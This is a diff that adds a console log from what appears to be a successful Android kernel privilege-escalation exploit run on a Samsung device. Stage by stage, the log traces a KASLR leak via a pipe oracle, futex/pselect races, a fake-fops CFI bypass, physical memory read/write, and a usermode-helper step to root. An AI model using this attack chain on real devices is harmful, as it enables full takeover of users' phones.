@@ -1,0 +1,246 @@
+[32m[+] [0mpreload supervisor pid=7486 attempts=24 base_delay=20000 p0_timeout=180 timeout=300
+[32m[+] [0mexploit attempt=1/24 pid=7488 delay=15000 p0_offset=scan
+[32m[+] [0mstartup context pid=7488 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[32m[+] [0mstartup limits pid=7488 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[32m[+] [0mbuild config pid=7488 label=pa1q-S931BXXU1AYB4-app-physical-p0-oracle stack_writer=pselect reclaim=legacy fops=bank pipe=before-fops
+[32m[+] [0mp0 profile pid=7488 phys_offset=0000000080000000 kernel_phys_load=00000000a8000000 delta=0000000028000000 slide_logger=ffffff80296553d5 bootid_data=ffffff802a2e75e8 init_task=ffffff802a15cd00 root_tg=ffffff802a3bed00 sysctl_bootid=ffffff802a4c2f28
+[33m[*] [0mslide source mode=p0
+[33m[*] [0mp0 pipe oracle prepared base=ffffff892be60000 pipes=240 gate_slots=1
+[33m[*] [0mmm leaked=ffffff8a60246e00 base=ffffff8a60240000 object_index=22
+[33m[*] [0mmm target-neighbor slab queued for late drain
+[33m[*] [0mmm late cpu-partial drain triggers=32
+[33m[*] [0msk_buff reclaim sends=4/4 mode=1
+[33m[*] [0mkernel page cleanup stage=kernelsnitch begin mode=1 base=ffffff8a60240000
+[33m[*] [0mkernel page cleanup stage=kernelsnitch done mode=1
+[33m[*] [0mkernel page cleanup stage=prepare-children begin count=800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=200/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=400/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=600/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=800/800
+[33m[*] [0mkernel page cleanup stage=prepare-children done base=ffffff8a60240000
+[33m[*] [0mkernel page prepare mode=1 attempt=1/2 elapsed_ms=1691 base=ffffff8a60240000
+[32m[+] [0mslide child context stack_writer=pselect pid=14056 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=14058
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=14058
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=14057
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=14057
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=14057
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=14057
+[33m[*] [0mslide pi stage=writer-enter tid=14057
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=14058
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=8 errno=0 elapsed_usec=100117 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=14057 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mp0 physical slot=0 write attempt=1/1 delay=15000 nfds=320 pad=0
+[33m[*] [0mp0 gate marker pipe=45 offset=0
+[33m[*] [0mp0 pipe gate hits=1 changed=0
+[33m[*] [0mp0 reference keeper pid=14060 pipe=45
+[32m[+] [0mslide child context stack_writer=pselect pid=14061 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=14063
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=14063
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=14062
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=14062
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=14062
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=14062
+[33m[*] [0mslide pi stage=writer-enter tid=14062
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=14063
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=3 errno=0 elapsed_usec=100121 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=14062 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mp0 physical slot=1 write attempt=1/1 delay=15000 nfds=320 pad=0
+[33m[*] [0mp0 fingerprint sample w0=17ffff1512800176 w1=6b11021f72baf6b1 w2=a9037bfdd10103ff w3=913b6129d0010c69 w4=f942a458340009c8 w5=a9bc7bfdd503233f w6=f944166854000100 w7=b4000f60aa0003f3
+[33m[*] [0mp0 fingerprint pipe=45 best=8 second=0 slide=00000000
+[33m[*] [0mp0 fingerprint changed=1 best=8 second=0 slide=00000000
+[32m[+] [0mslide child context stack_writer=pselect pid=14065 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=14068
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=14068
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=14066
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=14066
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=14066
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=14066
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=14068
+[33m[*] [0mslide pi stage=writer-enter tid=14066
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=3 errno=0 elapsed_usec=100116 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=14066 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mp0 physical slot=2 write attempt=1/1 delay=15000 nfds=320 pad=0
+[32m[+] [0mslide child context stack_writer=pselect pid=14070 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=14072
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=14072
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=14071
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=14071
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=14071
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=14071
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=14072
+[33m[*] [0mslide pi stage=writer-enter tid=14071
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=2 errno=0 elapsed_usec=100115 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=14071 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mp0 physical slot=3 write attempt=1/1 delay=15000 nfds=320 pad=0
+[33m[*] [0mp0 physical restore triggers gate=1 probe=1 gate_page=fffffffe29809000 probe_page=fffffffe00a07c00
+[32m[+] [0mp0 physical elapsed_ms=4718; resolving virtual kernel base
+[33m[*] [0mp0 pipe oracle prepared base=ffffff88eb868000 pipes=240 gate_slots=1
+[33m[*] [0mmm leaked=ffffff88fc456e00 base=ffffff88fc450000 object_index=22
+[33m[*] [0mmm target-neighbor slab queued for late drain
+[33m[*] [0mmm late cpu-partial drain triggers=32
+[33m[*] [0msk_buff reclaim sends=4/4 mode=1
+[33m[*] [0mkernel page cleanup stage=kernelsnitch begin mode=1 base=ffffff88fc450000
+[33m[*] [0mkernel page cleanup stage=kernelsnitch done mode=1
+[33m[*] [0mkernel page cleanup stage=prepare-children begin count=800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=200/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=400/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=600/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=800/800
+[33m[*] [0mkernel page cleanup stage=prepare-children done base=ffffff88fc450000
+[33m[*] [0mkernel page prepare mode=1 attempt=1/2 elapsed_ms=2136 base=ffffff88fc450000
+[32m[+] [0mslide child context stack_writer=pselect pid=20494 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=20496
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=20496
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=20495
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=20495
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=20495
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=20495
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=20496
+[33m[*] [0mslide pi stage=writer-enter tid=20495
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=8 errno=0 elapsed_usec=100120 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=20495 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mp0 physical slot=0 write attempt=1/1 delay=15000 nfds=320 pad=0
+[33m[*] [0mp0 gate marker pipe=56 offset=0
+[33m[*] [0mp0 pipe gate hits=1 changed=0
+[33m[*] [0mp0 reference keeper pid=20498 pipe=56
+[32m[+] [0mslide child context stack_writer=pselect pid=20499 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=20501
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=20501
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=20500
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=20500
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=20500
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=20500
+[33m[*] [0mslide pi stage=writer-enter tid=20500
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=20501
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=3 errno=0 elapsed_usec=100122 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=20500 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mp0 physical slot=1 write attempt=1/1 delay=15000 nfds=320 pad=0
+[33m[*] [0mp0 virtual probe pipe=56 offset=3824 pointer=ffffffd58c93b148
+[33m[*] [0mp0 virtual probe changed=1 pointer=ffffffd58c93b148
+[32m[+] [0mslide child context stack_writer=pselect pid=20503 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=20505
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=20505
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=20504
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=20504
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=20504
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=20504
+[33m[*] [0mslide pi stage=writer-enter tid=20504
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=20505
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=3 errno=0 elapsed_usec=100117 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=20504 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mp0 physical slot=2 write attempt=1/1 delay=15000 nfds=320 pad=0
+[32m[+] [0mslide child context stack_writer=pselect pid=20507 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=20509
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=20509
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=20508
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=20508
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=20508
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=20508
+[33m[*] [0mslide pi stage=writer-enter tid=20508
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=20509
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=2 errno=0 elapsed_usec=100116 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=20508 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mp0 physical slot=3 write attempt=1/1 delay=15000 nfds=320 pad=0
+[33m[*] [0mp0 physical restore triggers gate=1 probe=1 gate_page=fffffffe23f11400 probe_page=fffffffe00a8ca40
+[32m[+] [0mp0 virtual elapsed_ms=4784 ashmem_fops=ffffffd58c93b148 base=ffffffd58b600000
+[32m[+] [0mslide-kaslr-ok source=physical-data pid=7488 base=ffffffd58b600000 virtual_slide=000000150b600000 p0_offset=00000000
+[33m[*] [0mfresh physrw pipe page=ffffff8849e90000
+[33m[*] [0mmm leaked=ffffff89fbabd500 base=ffffff89fbab8000 object_index=17
+[33m[*] [0mmm target-neighbor slab queued for late drain
+[33m[*] [0mmm late cpu-partial drain triggers=32
+[33m[*] [0msk_buff reclaim sends=4/4 mode=0
+[33m[*] [0mkernel page cleanup stage=kernelsnitch begin mode=0 base=ffffff89fbab8000
+[33m[*] [0mkernel page cleanup stage=kernelsnitch done mode=0
+[33m[*] [0mkernel page cleanup stage=prepare-children begin count=800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=200/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=400/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=600/800
+[33m[*] [0mkernel page cleanup stage=prepare-children progress=800/800
+[33m[*] [0mkernel page cleanup stage=prepare-children done base=ffffff89fbab8000
+[33m[*] [0mkernel page prepare mode=0 attempt=1/2 elapsed_ms=3260 base=ffffff89fbab8000
+[33m[*] [0mapp fops stage=prepare-return base=ffffff89fbab8000
+[33m[*] [0mapp fops stage=trigger-enter base=ffffff89fbab8000
+[33m[*] [0mdurable log checkpoint stage=fops-page-held
+[31m[-] [0mdurable log checkpoint skipped stage=fops-page-held mode=0140777
+[33m[*] [0mp0 reference keeper pid=30068 pipe=0
+[33m[*] [0mapp fops slide route parent=ffffff89fbab9180 target=ffffffd58d929ef0 lock=ffffff89fbabc380 configured_delay=15000 consume_delay=15000 fine_ticks=0
+[32m[+] [0mslide child context stack_writer=pselect pid=30069 uid=2000 euid=2000 gid=2000 egid=2000 attr=u:r:shell:s0 enforce=1
+[33m[*] [0mslide pi stage=owner-target-locked tid=30071
+[33m[*] [0mslide pi stage=owner-chain-lock-enter tid=30071
+[33m[*] [0mslide pi stage=cmp-enter waiter_tid=30070
+[33m[*] [0mslide pi stage=cmp-return ret=-1 errno=35 polls=1
+[33m[*] [0mslide pi stage=deadlock-accepted
+[33m[*] [0mslide wait_requeue_pi ret=-1 errno=110
+[33m[*] [0mslide pi stage=wait-timeout-accepted tid=30070
+[33m[*] [0mslide pi stage=waiter-unlock-enter tid=30070
+[33m[*] [0mslide pi stage=waiter-unlock-return tid=30070
+[33m[*] [0mslide pi stage=writer-enter tid=30070
+[33m[*] [0mslide pi stage=owner-chain-lock-return tid=30071
+[33m[*] [0mslide pselect returned nfds=320 pad=0 ret=7 errno=0 elapsed_usec=100121 ready=1 seen=1 entered=1 calls=1 sched_ok=1 last_sched_ret=0 last_sched_errno=0
+[33m[*] [0mslide pi stage=writer-return tid=30070 sched_ok=1 window=1
+[33m[*] [0mp0 physical write status=0 ok=1
+[33m[*] [0mapp fops stage=trigger-return attempt=1 triggered=1
+[33m[*] [0mcfi fake fops span=ffffff89fbab9180-ffffff89fbab925f owner=0000000000000000 llseek=ffffffd58d929ef0 read=0000000000000000 write=0000000000000000
+[33m[*] [0mcfi scratch span=ffffff89fbaba180-ffffff89fbaba1a2 old=zero size=35
+[33m[*] [0mcfi write ret=35 errno=0
+[33m[*] [0mcfi llseek before=ffffffd58d929ef0 want=ffffffd58b9a4694 slot=ffffff89fbab9188
+[33m[*] [0mcfi read ret=35 errno=0
+[33m[*] [0mp0 restore page=fffffffe23f11400 read=8 needed=0 write=0 verify=8 before=0000000000000000 after=0000000000000000
+[33m[*] [0mp0 restore page=fffffffe00a8ca40 read=8 needed=0 write=0 verify=8 before=0000000000000000 after=0000000000000000
+[33m[*] [0mcfi restoring misc_fops target=ffffffd58d929ef0 value=ffffffd58c93b148
+[33m[*] [0mcfi starting pipe physrw
+[33m[*] [0mpipe caches normal1k=ffffff8057002b00 normal2k=ffffff8057002c00 cgroup1k=ffffff8800b02500 cgroup2k=ffffff8800b02600 selected=ffffff8800b02600
+[33m[*] [0mpipe page idx=0 page=ffffff8849e90000 head=fffffffe2127a400 cache08=ffffff8800b02600 cache10=dead000000000122 cache18=0000000000000000 cache20=0000000000000000 type=ffffffff match=1
+[33m[*] [0mphys step pipe probe found=1 pipebuf=ffffff8849e90000 idx=46 scan=1/1/1
+[33m[*] [0mphys proof spans data=ffffff89fbabf000-ffffff89fbabf016 qword=ffffff89fbabf100-ffffff89fbabf107
+[33m[*] [0mphys step probed read done ok=1 idx=46
+[33m[*] [0mphys step probed write done ok=1
+[33m[*] [0mphys step read64 done ok=1 value=306365737562656e
+[33m[*] [0mphys proof64 restore=1 old=0000000000000000 now=0000000000000000
+[33m[*] [0mphys proof restore=1 size=23
+[33m[*] [0mroot configfs-pipe start uid=2000 fd=5
+[33m[*] [0mroot umh spans work=ffffff89fbabe000-ffffff89fbabe06f data=ffffff89fbabe200-ffffff89fbabe367 selinux=ffffffd58da20e98 old=1
+[33m[*] [0mroot umh queued wq=ffffff8800b04c00 pwq=ffffff805701ae00 pool=ffffff8001cf9400 work=ffffff89fbabe000 entry=ffffff89fbabe008 color=0 counters=0/0/1 writes=1/1/1/1/1/1/1
+[33m[*] [0mroot umh result wake=1 complete=1 retval=0 socket=1
+[33m[*] [0mroot umh scratch restore work=1/1 data=1/1
+[33m[*] [0mroot umh selinux left=0 intended root state old=1
+[33m[*] [0mroot p0 reference holder ready=1
+[33m[*] [0mapp fops slide attempt=1/3 triggered=1 verified=1 step=0 errno=0
+[32m[+] [0mpipe-physrw-summary pid=7488 done=1 root=1 kaslr=1 base=ffffffd58b600000 slide=000000150b600000
+[32m[+] [0mpipe physrw pid=7488 done=1 root=1 kaslr=1 read_ok=1 write_ok=1 rw64=1/1 uid=2000->0
+[32m[+] [0mstability keeper pid=30086 retaining reclaimed kernel pages
+[32m[+] [0mexploit completed attempt=1/24
+uid=2000(shell) gid=2000(shell) groups=2000(shell),1004(input),1007(log),1011(adb),1015(sdcard_rw),1028(sdcard_r),1078(ext_data_rw),1079(ext_obb_rw),3001(net_bt_admin),3002(net_bt),3003(inet),3006(net_bw_stats),3009(readproc),3011(uhid),3012(readtracefs) context=u:r:shell:s0
